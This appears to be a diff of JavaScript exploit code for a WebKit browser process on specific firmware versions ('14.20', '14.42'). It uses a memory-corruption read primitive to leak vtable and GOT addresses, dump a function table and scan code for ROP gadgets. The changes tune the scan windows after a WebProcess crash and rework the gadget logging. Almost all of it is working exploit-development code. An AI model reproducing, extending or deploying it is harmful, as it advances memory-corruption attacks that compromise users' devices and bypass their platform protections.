@@ -31,12 +31,13 @@ const TEXT_SCAN_CHUNK = 0x100000;
 const SLOT4_WIN_BACK = 0x400000;
 const SLOT4_WIN_FWD = 0x1000000;
 // Text window B: end of text near VT (14.20 pivot/capture at VT-0x6c86f5).
-const TAIL_WIN_START = 0xc00000;
-const TAIL_WIN_END = 0x400000;
-// GOT window: VT + 0x100000 .. VT + 0x400000 (3 MiB). 14.20 GOT is at
-// VT + 0x1cf000; the chain reads up to +0x4fd0 from there.
+const TAIL_WIN_START = 0x740000;
+const TAIL_WIN_END = 0x640000;
+// GOT window: VT + 0x100000 .. VT + 0x200000 (1 MiB). 14.20 GOT is at
+// VT + 0x1cf000; the chain reads up to +0x4fd0 from there. The next 1 MiB
+// window (+0x200000) crashed the WebProcess on 14.42, so stay in this one.
 const GOT_WIN_BACK = 0x100000;
-const GOT_WIN_LEN = 0x300000;
+const GOT_WIN_LEN = 0x100000;
 const LIB_LO = 0x800000000;
 const LIB_HI = 0x900000000;
 // Module-like value filter for GOT classification (margin around VT).
@@ -673,6 +674,17 @@ async function fr_finish_init() {
         slots.push('s' + i + '=' + offhex(v - vt));
       }
       fr_log('MEASURE-FUNCTION-VTABLE', slots.join('|'));
+      // 14.20 has the callable table (wk_function_ap) 0x8180 below this
+      // observer wrapper vtable. Dump 0x100 bytes around that candidate.
+      const ft = fr_function_ap - 0x8180;
+      const tb = fr_read_memory(ft - 0x80, 0x100, 'FUNCTION-TABLE-CAND');
+      const ftEntries = [];
+      for (let off = 0; off + 8 <= 0x100; off += 8) {
+        const v = rd_u64(tb, off);
+        if (v === 0) continue;
+        ftEntries.push('0x' + (off - 0x80).toString(16) + ':' + offhex(v - vt));
+      }
+      fr_log('MEASURE-FUNCTION-TABLE-CAND', 'candDelta=' + offhex(ft - vt) + '|' + ftEntries.join(','));
     }
     const apDelta = fr_client_ap && fr_fake_client_vt ? fr_client_ap - fr_fake_client_vt : 0;
     fr_log(
@@ -686,7 +698,7 @@ async function fr_finish_init() {
     );
 
     fr_scan_got();
-    fr_scan_text();
+    await fr_scan_text();
     fr_log('MEASURE-DONE', 'vt=' + hex64(vt) + '|cycles=' + fr_stage + '/' + FR_MAX_CYCLES + '|beacons=' + beacon_seq);
     verdict('MEASURE_OK cycles=' + fr_stage, true);
   } catch (e) {
@@ -786,7 +798,7 @@ function fr_scan_got() {
   }
   // Dump external entries (slot delta from VT @ absolute pointer) for
   // offline setjmp/longjmp/libkernel-cluster identification.
-  for (let i = 0; i < ext.length && i < 192; i += 8) {
+  for (let i = 0; i < ext.length && i < 256; i += 8) {
     fr_log(
       'MEASURE-GOT-EXT-' + i,
       ext
@@ -847,7 +859,7 @@ function fr_ctx_hex(off, patLen, len) {
   return out;
 }
 
-function fr_scan_text() {
+async function fr_scan_text() {
   const vt = fr_vt_num();
   const chunk = Math.min(TEXT_SCAN_CHUNK, Number(fr_corrupted.length) || TEXT_SCAN_CHUNK);
   const firstMap = new Array(256).fill(null);
@@ -855,12 +867,31 @@ function fr_scan_text() {
     const g = GADGETS[gi];
     g.count = 0;
     g.hits = [];
+    g.logged = 0;
     if (!firstMap[g.pat[0]]) firstMap[g.pat[0]] = [];
     firstMap[g.pat[0]].push(g);
   }
   let chunks = 0;
   let bytes = 0;
-  function scanWindow(label, startAbs, size, note) {
+  function flushGadgets(label) {
+    for (let gi = 0; gi < GADGETS.length; gi++) {
+      const g = GADGETS[gi];
+      const pending = g.hits.slice(g.logged);
+      g.logged = g.hits.length;
+      if (!pending.length) continue;
+      fr_log('MEASURE-GADGET-COUNT-' + g.name, g.count + '|win=' + label);
+      for (let i = 0; i < pending.length && i < 24; i += 6) {
+        fr_log(
+          'MEASURE-GADGET-' + g.name + '-' + label + '-' + (i / 6),
+          pending
+            .slice(i, i + 6)
+            .map((h) => offhex(h.delta) + ':' + h.ctx)
+            .join(','),
+        );
+      }
+    }
+  }
+  async function scanWindow(label, startAbs, size, note) {
     if (size <= 0) return;
     const chunksTotal = Math.ceil(size / chunk);
     fr_log(
@@ -877,6 +908,7 @@ function fr_scan_text() {
     for (let ci = 0; ci < chunksTotal; ci++) {
       if (fr_stage + 3 + 4 > FR_MAX_CYCLES) {
         fr_log('MEASURE-TEXT-SKIP', label + '|cycleBudget|stage=' + fr_stage + '|idx=' + ci + '/' + chunksTotal + '|max=' + FR_MAX_CYCLES);
+        flushGadgets(label);
         return;
       }
       const off = ci * chunk;
@@ -920,10 +952,12 @@ function fr_scan_text() {
             '|cycles=' + fr_stage,
         );
       }
+      await fr_yield(0);
     }
+    flushGadgets(label);
   }
   if (fr_is_lib_ptr(fr_client_slot4)) {
-    scanWindow(
+    await scanWindow(
       'SLOT4',
       fr_client_slot4 - SLOT4_WIN_BACK,
       SLOT4_WIN_BACK + SLOT4_WIN_FWD,
@@ -932,20 +966,10 @@ function fr_scan_text() {
   } else {
     fr_log('MEASURE-TEXT-WIN-SKIP', 'SLOT4|slot4=' + hex64(fr_client_slot4));
   }
-  scanWindow('TAIL', vt - TAIL_WIN_START, TAIL_WIN_START - TAIL_WIN_END, 'vt=' + hex64(vt));
+  await scanWindow('TAIL', vt - TAIL_WIN_START, TAIL_WIN_START - TAIL_WIN_END, 'vt=' + hex64(vt));
   fr_log('MEASURE-TEXT-DONE', 'bytes=0x' + bytes.toString(16) + '|chunks=' + chunks + '|cycles=' + fr_stage);
   for (let gi = 0; gi < GADGETS.length; gi++) {
-    const g = GADGETS[gi];
-    fr_log('MEASURE-GADGET-COUNT-' + g.name, String(g.count));
-    for (let i = 0; i < g.hits.length && i < 24; i += 6) {
-      fr_log(
-        'MEASURE-GADGET-' + g.name + '-' + (i / 6),
-        g.hits
-          .slice(i, i + 6)
-          .map((h) => offhex(h.delta) + ':' + h.ctx)
-          .join(','),
-      );
-    }
+    fr_log('MEASURE-GADGET-TOTAL-' + GADGETS[gi].name, String(GADGETS[gi].count));
   }
 }
 //#endregion
